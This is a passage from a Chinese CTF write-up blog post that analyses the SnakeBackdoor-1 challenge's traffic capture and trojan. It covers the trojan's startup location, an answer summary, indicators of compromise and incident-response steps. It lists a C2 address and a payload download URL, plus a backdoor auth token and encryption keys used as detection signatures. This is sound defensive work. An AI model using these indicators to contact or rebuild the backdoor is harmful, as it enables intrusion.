class="line">    <span class="built_in">print</span>(pt[:-pt[-<span class="number">1</span>]])                        <span class="comment"># 末字节是填充长度</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>关于「启动项位置」</strong>，证据链是明确的：</p>
+<ol>
+<li>样本的导入表里<strong>没有</strong>任何写文件的 API（无 <code>open/fopen/creat/fwrite</code> 到文件的调用），无法自安装；</li>
+<li>样本的 <code>.rodata</code>（524 B）里<strong>没有</strong>任何路径字符串，<code>strings</code> 扫全文件只找到 <code>192.168.1.201</code> 一个地址；</li>
+<li>pcap 里 C2 的 6 条命令也没有写 <code>/etc/cron*</code>、<code>/etc/systemd/system/*.service</code>、<code>rc.local</code> 或 <code>~/.bashrc</code> 的动作；</li>
+<li>唯一的启动动作是 <code>frame 31190</code> 的 <code>/tmp/python3.13</code>，由后门以 root 手动执行。</li>
+</ol>
+<p>所以第 5 问的答案是 <strong><code>/tmp/python3.13</code></strong>——木马以「伪装成 Python 解释器」的路径常驻 <code>/tmp</code>，靠攻击者手动拉起。这一点在应急时很重要：<code>/tmp</code> 重启即清空，说明攻击者<strong>还没有</strong>做持久化，处置窗口还在。</p>
+<blockquote>
+<p>如果题目预期的是 <code>systemd</code>&#x2F;<code>cron</code> 路径，那么这份 pcap 与样本里都不存在对应证据，不要硬凑。</p>
+</blockquote>
+<h2 id="八、五问答案汇总"><a href="#八、五问答案汇总" class="headerlink" title="八、五问答案汇总"></a>八、五问答案汇总</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">1) 后台口令      zxcv*****123            → flag&#123;zxcv*****123&#125;</span><br><span class="line">2) 漏洞会话      POST /admin/preview      Jinja2 SSTI，exp 见第四节</span><br><span class="line">3) 后门木马      shell.zip → /tmp/python3.13   ELF64 反向连接马</span><br><span class="line">4) 外联/密钥     192.168.1.201:58782      密钥 ac46fb610b313b4f32fc642d8834b456</span><br><span class="line">5) 启动项位置    /tmp/python3.13          root 手动执行，样本无持久化</span><br></pre></td></tr></table></figure>
+
+<h2 id="九、IOC-与检测建议"><a href="#九、IOC-与检测建议" class="headerlink" title="九、IOC 与检测建议"></a>九、IOC 与检测建议</h2><p><strong>网络侧</strong></p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>C2</td>
+<td><code>192.168.1.201:58782</code></td>
+</tr>
+<tr>
+<td>载荷分发</td>
+<td><code>192.168.1.201:8080/shell.zip</code></td>
+</tr>
+<tr>
+<td>流量特征</td>
+<td>首包 4 字节固定 <code>34 95 20 46</code>；后续每帧 <code>4 字节大端长度 + 16 倍数密文</code>，长度 ≤ <code>0x1000</code></td>
+</tr>
+<tr>
+<td>HTTP 特征</td>
+<td>请求头 <code>X-Token-Auth: 3011aa21232beb7504432bfa90d32779</code>；POST 体 <code>data=&lt;hex&gt;</code></td>
+</tr>
+</tbody></table>
+<p><strong>主机侧</strong></p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>落地文件</td>
+<td><code>/tmp/python3.13</code>（ELF，SHA-256 <code>8f660f5c...</code>）</td>
+</tr>
+<tr>
+<td>标记文件</td>
+<td><code>/tmp/hacked</code>（内容 <code>hach by hahahah</code>）</td>
+</tr>
+<tr>
+<td>进程特征</td>
+<td>名为 <code>python3.13</code> 但父进程是 web 服务、且无 <code>.py</code> 参数</td>
+</tr>
+<tr>
+<td>Web 侧</td>
+<td><code>app.py</code> 中出现 <code>error_handler_spec</code> 赋值、<code>RC4</code> 常量 <code>v1p3r_5tr1k3_k3y</code></td>
+</tr>
+</tbody></table>
+<p><strong>处置顺序</strong>：先摘掉 C2 出站（<code>58782</code>），再抓 <code>/tmp/python3.13</code> 与内存镜像，最后清 <code>/tmp/hacked</code> 并审计 <code>app.py</code> 是否还有残留的 404 处理器。</p>
+<h2 id="十、复盘：这道题真正考什么"><a href="#十、复盘：这道题真正考什么" class="headerlink" title="十、复盘：这道题真正考什么"></a>十、复盘：这道题真正考什么</h2><ol>
+<li><strong>判据要选对</strong>。爆破题里「页面文字」不可靠，<code>302</code> 才是硬信号；同一条口令提交两次也别慌，去重后就是唯一解。</li>
+<li><strong>混淆壳有固定节奏</strong>。32 层看着吓人，但每层长度线性收窄 76~80 B，写个循环就到底了；真正的内容只有最后 320 字节。</li>
+<li><strong>别信样本里的文案</strong>。”AES&#x2F;ECB” 是假的，FK&#x2F;CK 常量才是真的——这是国密题常见的陷阱。</li>
+<li><strong>密钥不一定要硬编码</strong>。这题把密钥藏在 <code>srand(seed) + rand()</code> 里，seed 又在明文握手中，等于把钥匙挂在门上；只要肯逆 <code>main</code> 的 30 行就能拿到。</li>
+<li><strong>「没有证据」也是结论</strong>。第 5 问如果按套路写 <code>/etc/cron.d/xxx</code> 就是编造；用「无写文件 API + 无路径字符串 + C2 无持久化命令」三条反证，反而更经得起追问。</li>
+</ol>
+<hr>
+<p><em>样本仅在离线环境分析，未连接任何真实 C2。文中口令、flag 与主机地址均已按需打码&#x2F;保留内网段。</em></p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://xingying-z.github.io">xingying</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://xingying-z.github.io/2026/12/08/snakebackdoor-1/">https://xingying-z.github.io/2026/12/08/snakebackdoor-1/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://xingying-z.github.io" target="_blank">星萤</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/%E9%95%BF%E5%9F%8E%E6%9D%AF/">长城杯</a><a class="post-meta__tags" href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/">流量分析</a><a class="post-meta__tags" href="/tags/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">应急响应</a></div><div class="post-share"><div class="social-share" data-image="/img/snakebackdoor-1/cover.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="/pluginsSrc/butterfly-extsrc/sharejs/dist/css/share.min.css?v=1.1.6" media="print" onload="this.media='all'"><script src="/pluginsSrc/butterfly-extsrc/sharejs/dist/js/social-share.min.js?v=1.1.6" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/12/08/2025-greatwall-ezflag-writeup/" title="长城杯 2025 EzFlag 逆向 Writeup"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">长城杯 2025 EzFlag 逆向 Writeup</div></div><div class="info-2"><div class="info-item-1">20KB 的 C++ ELF：两个"候选字母表"的陷阱、斐波那契下标查表、64 位回绕，以及一个反直觉的发现——这个程序其实跑不完。</div></div></div></a><a class="pagination-related" href="/2026/10/28/hello-world/" title="你好，世界"><img class="cover" src="/img/cover-1.svg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">你好，世界</div></div><div class="info-2"><div class="info-item-1">第一篇文章，聊聊为什么要有一个自己的博客。</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/12/09/rsa-nestingdoll-writeup/" title="2025 长城杯 RSA_NestingDoll：嵌套 RSA 的光滑素因子剥离"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-09</div><div class="info-item-2">2025 长城杯 RSA_NestingDoll：嵌套 RSA 的光滑素因子剥离</div></div><div class="info-2"><div class="info-item-1">外层 4096-bit 模数的四个素因子都满足 P-1 = inner·S，其中 inner 是内层 RSA 的 512-bit 素因子、S 全部小于 2^20。用小素数增量剥离先破外层，再由 gcd(n1, P-1) 反推内层素因子，看似坚不可摧的 n1 就此瓦解。</div></div></div></a><a class="pagination-related" href="/2026/12/08/2025-greatwall-ezflag-writeup/" title="长城杯 2025 EzFlag 逆向 Writeup"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-08</div><div class="info-item-2">长城杯 2025 EzFlag 逆向 Writeup</div></div><div class="info-2"><div class="info-item-1">20KB 的 C++ ELF：两个"候选字母表"的陷阱、斐波那契下标查表、64 位回绕，以及一个反直觉的发现——这个程序其实跑不完。</div></div></div></a><a class="pagination-related" href="/2026/12/08/snakebackdoor-6/" title="SnakeBackdoor-6 流量分析复现：从 SSTI 到魔改 SM4"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-08</div><div class="info-item-2">SnakeBackdoor-6 流量分析复现：从 SSTI 到魔改 SM4</div></div><div class="info-2"><div class="info-item-1">从 7.8 MB 的 attack.pcap 出发，还原后台爆破、SSTI、404 内存马、加密 ELF 木马与魔改 SM4 的 C2 回传，最终定位服务器上的 flag。</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/avatar.svg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">xingying</div><div class="author-info-description">一个探索者。</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">6</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">14</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xingying-z"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/xingying-z" target="_blank" title="GitHub"><i class="fab fa-github" style="color: #24292e;"></i></a><a class="social-icon" href="mailto:you@example.com" target="_blank" title="Email"><i class="fas fa-envelope" style="color: #4a7dbe;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">祝你今天愉快，你明天的愉快，留着我明天再祝。</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%80%E3%80%81%E7%BB%93%E8%AE%BA%E9%80%9F%E8%A7%88"><span class="toc-number">1.</span> <span class="toc-text">一、结论速览</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%8C%E3%80%81%E7%8E%B0%E5%9C%BA%E4%B8%8E%E6%96%87%E4%BB%B6%E6%8C%87%E7%BA%B9"><span class="toc-number">2.</span> <span class="toc-text">二、现场与文件指纹</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%89%E3%80%81%E7%AC%AC-1-%E9%97%AE%EF%BC%9A%E7%88%86%E7%A0%B4%E6%88%90%E5%8A%9F%E7%9A%84%E5%90%8E%E5%8F%B0%E5%8F%A3%E4%BB%A4"><span class="toc-number">3.</span> <span class="toc-text">三、第 1 问：爆破成功的后台口令</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#3-1-%E5%85%88%E6%8A%8A%E3%80%8C%E6%88%90%E5%8A%9F%E3%80%8D%E7%9A%84%E5%88%A4%E6%8D%AE%E5%AE%9A%E4%B8%8B%E6%9D%A5"><span class="toc-number">3.1.</span> <span class="toc-text">3.1 先把「成功」的判据定下来</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-2-%E5%AD%97%E5%85%B8%E9%95%BF%E4%BB%80%E4%B9%88%E6%A0%B7"><span class="toc-number">3.2.</span> <span class="toc-text">3.2 字典长什么样</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-3-%E9%AA%8C%E8%AF%81"><span class="toc-number">3.3.</span> <span class="toc-text">3.3 验证</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E3%80%81%E7%AC%AC-2-%E9%97%AE%EF%BC%9A%E6%BC%8F%E6%B4%9E%E4%BC%9A%E8%AF%9D%E4%B8%8E-exp"><span class="toc-number">4.</span> <span class="toc-text">四、第 2 问：漏洞会话与 exp</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#4-1-%E5%90%8E%E5%8F%B0%E9%9D%A2%E6%9D%BF%E6%9A%B4%E9%9C%B2%E4%BA%86%E4%B8%80%E4%B8%AA%E6%A8%A1%E6%9D%BF%E6%B8%B2%E6%9F%93%E7%82%B9"><span class="toc-number">4.1.</span> <span class="toc-text">4.1 后台面板暴露了一个模板渲染点</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-2-%E6%94%BB%E5%87%BB%E8%80%85%E7%9A%84%E4%B8%89%E6%AD%A5%E6%8E%A2%E6%B5%8B"><span class="toc-number">4.2.</span> <span class="toc-text">4.2 攻击者的三步探测</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-3-exp"><span class="toc-number">4.3.</span> <span class="toc-text">4.3 exp</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%94%E3%80%81%E7%AC%AC-3-%E9%97%AE%EF%BC%9A32-%E5%B1%82%E5%A3%B3%E4%B8%8E-404-%E5%90%8E%E9%97%A8"><span class="toc-number">5.</span> <span class="toc-text">五、第 3 问：32 层壳与 404 后门</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#5-1-%E8%A7%A3%E6%B7%B7%E6%B7%86"><span class="toc-number">5.1.</span> <span class="toc-text">5.1 解混淆</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-2-%E5%90%8E%E9%97%A8%E6%BA%90%E7%A0%81"><span class="toc-number">5.2.</span> <span class="toc-text">5.2 后门源码</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-3-%E5%90%8E%E9%97%A8%E5%AE%A2%E6%88%B7%E7%AB%AF"><span class="toc-number">5.3.</span> <span class="toc-text">5.3 后门客户端</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AD%E3%80%81%E7%AC%AC-4-%E9%97%AE%EF%BC%9A%E6%9C%A8%E9%A9%AC%E6%8A%95%E9%80%92%E4%B8%8E-C2-%E5%A4%96%E8%81%94"><span class="toc-number">6.</span> <span class="toc-text">六、第 4 问：木马投递与 C2 外联</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#6-1-%E5%90%8E%E9%97%A8%E9%87%8C%E5%8F%91%E7%94%9F%E7%9A%84-7-%E6%9D%A1%E5%91%BD%E4%BB%A4"><span class="toc-number">6.1.</span> <span class="toc-text">6.1 后门里发生的 7 条命令</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-2-shell-zip-%E4%B8%8E%E6%A0%B7%E6%9C%AC%E6%8C%87%E7%BA%B9"><span class="toc-number">6.2.</span> <span class="toc-text">6.2 shell.zip 与样本指纹</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-3-%E8%BF%9E%E6%8E%A5%E8%A1%8C%E4%B8%BA"><span class="toc-number">6.3.</span> <span class="toc-text">6.3 连接行为</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-4-%E9%A1%BA%E6%89%8B%E6%8D%9E%E5%88%B0%E7%9A%84%E7%AC%AC%E4%BA%8C%E6%9E%9A-flag"><span class="toc-number">6.4.</span> <span class="toc-text">6.4 顺手捞到的第二枚 flag</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%83%E3%80%81%E7%AC%AC-5-%E9%97%AE%EF%BC%9A%E6%9C%A8%E9%A9%AC%E9%80%86%E5%90%91"><span class="toc-number">7.</span> <span class="toc-text">七、第 5 问：木马逆向</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#7-1-%E9%9D%99%E6%80%81%E7%BB%93%E6%9E%84"><span class="toc-number">7.1.</span> <span class="toc-text">7.1 静态结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-2-%E4%B8%8D%E6%98%AF-AES%EF%BC%8C%E6%98%AF%E3%80%8C%E6%94%B9%E9%80%A0%E8%BF%87%E7%9A%84-SM4%E3%80%8D"><span class="toc-number">7.2.</span> <span class="toc-text">7.2 不是 AES，是「改造过的 SM4」</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-3-%E9%80%9A%E4%BF%A1%E5%AF%86%E9%92%A5%E6%98%AF%E3%80%8C%E7%AE%97%E5%87%BA%E6%9D%A5%E7%9A%84%E3%80%8D%EF%BC%8C%E4%B8%8D%E6%98%AF%E7%A1%AC%E7%BC%96%E7%A0%81"><span class="toc-number">7.3.</span> <span class="toc-text">7.3 通信密钥是「算出来的」，不是硬编码</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-4-C2-%E4%BC%9A%E8%AF%9D%E4%B8%8E%E3%80%8C%E5%90%AF%E5%8A%A8%E9%A1%B9%E3%80%8D"><span class="toc-number">7.4.</span> <span class="toc-text">7.4 C2 会话与「启动项」</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AB%E3%80%81%E4%BA%94%E9%97%AE%E7%AD%94%E6%A1%88%E6%B1%87%E6%80%BB"><span class="toc-number">8.</span> <span class="toc-text">八、五问答案汇总</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B9%9D%E3%80%81IOC-%E4%B8%8E%E6%A3%80%E6%B5%8B%E5%BB%BA%E8%AE%AE"><span class="toc-number">9.</span> <span class="toc-text">九、IOC 与检测建议</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8D%81%E3%80%81%E5%A4%8D%E7%9B%98%EF%BC%9A%E8%BF%99%E9%81%93%E9%A2%98%E7%9C%9F%E6%AD%A3%E8%80%83%E4%BB%80%E4%B9%88"><span class="toc-number">10.</span> <span class="toc-text">十、复盘：这道题真正考什么</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/09/rsa-nestingdoll-writeup/" title="2025 长城杯 RSA_NestingDoll：嵌套 RSA 的光滑素因子剥离">2025 长城杯 RSA_NestingDoll：嵌套 RSA 的光滑素因子剥离</a><time datetime="2026-12-08T16:55:00.000Z" title="发表于 2026-12-09 00:55:00">2026-12-09</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/08/2025-greatwall-ezflag-writeup/" title="长城杯 2025 EzFlag 逆向 Writeup">长城杯 2025 EzFlag 逆向 Writeup</a><time datetime="2026-12-08T15:58:00.000Z" title="发表于 2026-12-08 23:58:00">2026-12-08</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/08/snakebackdoor-6/" title="SnakeBackdoor-6 流量分析复现：从 SSTI 到魔改 SM4">SnakeBackdoor-6 流量分析复现：从 SSTI 到魔改 SM4</a><time datetime="2026-12-08T15:58:00.000Z" title="发表于 2026-12-08 23:58:00">2026-12-08</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/08/snakebackdoor-1/" title="SnakeBackdoor-1：从流量包到木马外联的完整复盘"><img src="/img/snakebackdoor-1/cover.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="SnakeBackdoor-1：从流量包到木马外联的完整复盘"/></a><div class="content"><a class="title" href="/2026/12/08/snakebackdoor-1/" title="SnakeBackdoor-1：从流量包到木马外联的完整复盘">SnakeBackdoor-1：从流量包到木马外联的完整复盘</a><time datetime="2026-12-08T15:30:00.000Z" title="发表于 2026-12-08 23:30:00">2026-12-08</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/28/hello-world/" title="你好，世界"><img src="/img/cover-1.svg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="你好，世界"/></a><div class="content"><a class="title" href="/2026/10/28/hello-world/" title="你好，世界">你好，世界</a><time datetime="2026-10-27T16:30:00.000Z" title="发表于 2026-10-28 00:30:00">2026-10-28</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2026 By xingying</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly</a></span></div><div class="footer_custom_text">用 <a href="https://hexo.io" target="_blank">Hexo</a> + <a href="https://butterfly.js.org" target="_blank">Butterfly</a> 搭的</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章…" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.7.0"></script></div></div></body></html>
